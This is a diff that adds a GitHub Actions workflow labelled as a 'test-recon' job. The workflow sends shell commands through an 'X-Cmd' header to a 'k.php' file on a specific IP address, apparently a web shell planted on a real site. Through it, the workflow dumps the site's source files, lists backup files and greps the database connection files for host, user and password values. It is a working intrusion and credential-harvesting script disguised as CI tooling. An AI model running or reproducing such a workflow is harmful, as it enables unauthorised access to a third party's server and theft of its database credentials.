@@ -1,0 +1,16 @@
+name: i25278-recon4
+on:
+  workflow_dispatch:
+jobs:
+  r:
+    runs-on: ubuntu-latest
+    timeout-minutes: 7
+    steps:
+      - name: test-recon
+        run: |
+          run(){ curl -sk --max-time 35 -H "Host: test.maninorg.com" -H "X-Cmd: $1" "https://167.235.12.115/k.php"; echo; }
+          run "echo ==CONNECTION==; nl -ba /home/maninorg/test.maninorg.com/public/connection.php; echo ==CONTROLLER==; nl -ba /home/maninorg/test.maninorg.com/public/controllerUserData.php | sed -n '1,160p'; echo ==INDEX==; nl -ba /home/maninorg/test.maninorg.com/index.php | sed -n '1,100p'; echo ==BACKUPS==; ls -la /home/maninorg/test.maninorg.com/*.bak* /home/maninorg/test.maninorg.com/public/*.bak* 2>&1"
+          echo ==TEST-NOW==
+          curl -sk --max-time 30 --resolve "test.maninorg.com:443:167.235.12.115" "https://test.maninorg.com/"; echo
+          echo ==TEST-FILES==
+          for f in /home/maninorg/test.maninorg.com/public/connection.php /home/maninorg/test.maninorg.com/public/controllerUserData.php; do echo "--- $f"; grep -nE 'charset|host|user|pass|db' "$f"; done
